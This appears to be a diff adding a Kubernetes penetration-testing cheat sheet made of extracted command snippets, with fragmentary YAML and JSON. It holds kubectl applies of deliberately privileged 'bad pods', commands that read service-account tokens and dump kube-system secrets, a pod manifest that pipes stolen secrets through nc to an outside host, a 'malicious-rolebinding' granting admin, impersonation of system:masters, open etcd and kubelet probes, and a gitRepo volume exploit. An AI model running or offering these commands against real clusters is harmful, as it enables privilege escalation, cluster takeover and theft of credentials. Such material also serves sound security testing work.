@@ -1,0 +1,115 @@
+kubectl apply -f https://raw.githubusercontent.com/BishopFox/badPods/main/manifests/everything-allowed/pod/everything-allowed-exec-pod.yaml
+kubectl apply -f https://raw.githubusercontent.com/BishopFox/badPods/main/manifests/priv-and-hostpid/pod/priv-and-hostpid-exec-pod.yaml
+kubectl apply -f https://raw.githubusercontent.com/BishopFox/badPods/main/manifests/priv/pod/priv-exec-pod.yaml
+kubectl apply -f https://raw.githubusercontent.com/BishopFox/badPods/main/manifests/hostpath/pod/hostpath-exec-pod.yaml
+kubectl apply -f https://raw.githubusercontent.com/BishopFox/badPods/main/manifests/hostpid/pod/hostpid-exec-pod.yaml
+kubectl apply -f https://raw.githubusercontent.com/BishopFox/badPods/main/manifests/hostnetwork/pod/hostnetwork-exec-pod.yaml
+kubectl apply -f https://raw.githubusercontent.com/BishopFox/badPods/main/manifests/hostipc/pod/hostipc-exec-pod.yaml
+kubectl apply -f https://raw.githubusercontent.com/BishopFox/badPods/main/manifests/nothing-allowed/pod/nothing-allowed-exec-pod.yaml
+kh.containers().criticalPaths().count()
+kh.containers().dedup().by("name").criticalPaths().count()
+kh.endpoints(EndpointExposure.ClusterIP).criticalPaths().count()
+kh.endpoints(EndpointExposure.NodeIP).criticalPaths().count()
+kh.endpoints(EndpointExposure.External).criticalPaths().count()
+kh.services().criticalPaths().count()
+kh.endpoints(EndpointExposure.External).criticalPaths().limit(local,1)
+.dedup().valueMap("serviceDns","port")
+.group().by("serviceDns").by("port")
+/var/run/secrets/kubernetes.io/serviceaccount/token
+/var/run/secrets/kubernetes.io/serviceaccount/namespace
+/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
+KUBERNETES_SERVICE_HOST=192.168.154.228
+KUBERNETES_SERVICE_PORT=443
+REDIS_MASTER_SERVICE_HOST=10.0.0.11
+REDIS_MASTER_SERVICE_PORT=6379
+REDIS_MASTER_PORT=tcp://10.0.0.11:6379
+REDIS_MASTER_PORT_6379_TCP=tcp://10.0.0.11:6379
+REDIS_MASTER_PORT_6379_TCP_PROTO=tcp
+REDIS_MASTER_PORT_6379_TCP_PORT=6379
+REDIS_MASTER_PORT_6379_TCP_ADDR=10.0.0.11
+$ kubectl -v9 auth can-i --list
+I1028 18:58:38.192352   76118 loader.go:359] Config loaded from file /home/example/.kube/config
+I1028 18:58:38.193847   76118 request.go:942] Request Body: {"kind":"SelfSubjectRulesReview","apiVersion":"authorization.k8s.io/v1","metadata":{"creationTimestamp":null},"spec":{"namespace":"default"},"status":{"resourceRules":null,"nonResourceRules":null,"incomplete":false}}
+I1028 18:58:38.193912   76118 round_trippers.go:419] curl -k -v -XPOST  -H "Accept: application/json, */*" -H "Content-Type: application/json" -H "User-Agent: kubectl/v1.14.10 (linux/amd64) kubernetes/f5757a1" 'https://1.2.3.4:5678/apis/authorization.k8s.io/v1/selfsubjectrulesreviews'
+I1028 18:58:38.295722   76118 round_trippers.go:438] POST https://1.2.3.4:5678/apis/authorization.k8s.io/v1/selfsubjectrulesreviews 201 Created in 101 milliseconds
+I1028 18:58:38.295760   76118 round_trippers.go:444] Response Headers:
+kubectl auth can-i --list
+kubectl auth can-i --list --namespace=kube-system
+NAMESPACE=$(cat "/var/run/secrets/kubernetes.io/serviceaccount/namespace")
+MASTER_URL="https://${KUBERNETES_SERVICE_HOST}:${KUBERNETES_SERVICE_PORT}"
+TOKEN=$(cat "/var/run/secrets/kubernetes.io/serviceaccount/token")
+curl "${MASTER_URL}/apis/authorization.k8s.io/v1/selfsubjectrulesreviews" \
+--cacert "/var/run/secrets/kubernetes.io/serviceaccount/ca.crt" \
+--header "Authorization: Bearer ${TOKEN}" \
+--header "Content-Type: application/json" \
+--data '{"kind":"SelfSubjectRulesReview","apiVersion":"authorization.k8s.io/v1","spec":{"namespace":"'${NAMESPACE}'"}}'
+curl -v -H "Authorization: Bearer <jwt_token>" https://<master_ip>:<port>/api/v1/namespaces/kube-system/secrets/
+curl -k -v -H "Authorization: Bearer <jwt_token>" -H "Content-Type: application/json" https://<master_ip>:6443/api/v1/namespaces/default/secrets | jq -r '.items[].data'
+resources:
+- '*'
+verbs:
+apiVersion: v1
+kind: Pod
+metadata:
+name: alpine
+namespace: kube-system
+spec:
+containers:
+- name: alpine
+image: alpine
+command: ["/bin/sh"]
+args:
+"-c",
+'apk update && apk add curl --no-cache; cat /run/secrets/kubernetes.io/serviceaccount/token | { read TOKEN; curl -k -v -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" https://192.168.154.228:8443/api/v1/namespaces/kube-system/secrets; } | nc -nv 192.168.154.228 6666; sleep 100000',
+serviceAccountName: bootstrap-signer
+automountServiceAccountToken: true
+hostNetwork: true
+kubectl exec -it <POD NAME> -n <PODS NAMESPACE> –- sh
+"apiVersion": "rbac.authorization.k8s.io/v1",
+"kind": "RoleBinding",
+"metadata": {
+"name": "malicious-rolebinding",
+"namespaces": "default"
+"roleRef": {
+"apiGroup": "*",
+"kind": "ClusterRole",
+"name": "admin"
+"subjects": [
+"kind": "ServiceAccount",
+"name": "sa-comp"
+"namespace": "default"
+curl -k -v -X POST -H "Authorization: Bearer <JWT TOKEN>" -H "Content-Type: application/json" https://<master_ip>:<port>/apis/rbac.authorization.k8s.io/v1/namespaces/default/rolebindings -d @malicious-RoleBinging.json
+curl -k -v -X POST -H "Authorization: Bearer <COMPROMISED JWT TOKEN>" -H "Content-Type: application/json" https://<master_ip>:<port>/api/v1/namespaces/kube-system/secret
+curl -k -v -XGET -H "Authorization: Bearer <JWT TOKEN (of the impersonator)>" -H "Impersonate-Group: system:masters" -H "Impersonate-User: null" -H "Accept: application/json" https://<master_ip>:<port>/api/v1/namespaces/kube-system/secrets/
+cat /run/secrets/kubernetes.io/serviceaccount/token
+curl -k -v -H "Authorization: Bearer <jwt_token>" https://<master_ip>:<port>/api/v1/namespaces/default/secrets/
+curl -v -H "Authorization: Bearer <jwt_token>" https://<master_ip>:<port>/api/v1/namespaces/default/pods/
+curl -v -H "Authorization: Bearer <jwt_token>" https://<master_ip>:<port>/api/v1/namespaces/default/secrets/
+curl -v -H "Authorization: Bearer <jwt_token>" https://<master_ip:<port>/apis/extensions/v1beta1/namespaces/default/deployments
+curl -v -H "Authorization: Bearer <jwt_token>" https://<master_ip:<port>/apis/extensions/v1beta1/namespaces/default/daemonsets
+curl -k https://<IP Address>:4194
+curl -k https://<IP Address>:8080
+curl -k https://<IP Address>:(8|6)443/swaggerapi
+curl -k https://<IP Address>:(8|6)443/healthz
+curl -k https://<IP Address>:(8|6)443/api/v1
+curl -k https://<IP address>:2379
+curl -k https://<IP address>:2379/version
+etcdctl --endpoints=http://<MASTER-IP>:2379 get / --prefix --keys-only
+curl -k https://<IP address>:10250
+curl -k https://<IP address>:10250/metrics
+curl -k https://<IP address>:10250/pods
+curl -k https://<IP Address>:10255
+http://<external-IP>:10255/pods
+name: test-pd
+- image: alpine:latest
+command: ["sleep","86400"]
+name: test-container
+volumeMounts:
+- mountPath: /gitrepo
+name: gitvolume
+volumes:
+- name: gitvolume
+gitRepo:
+directory: g/.git
+repository: https://github.com/raesene/repopodexploit.git
+revision: main
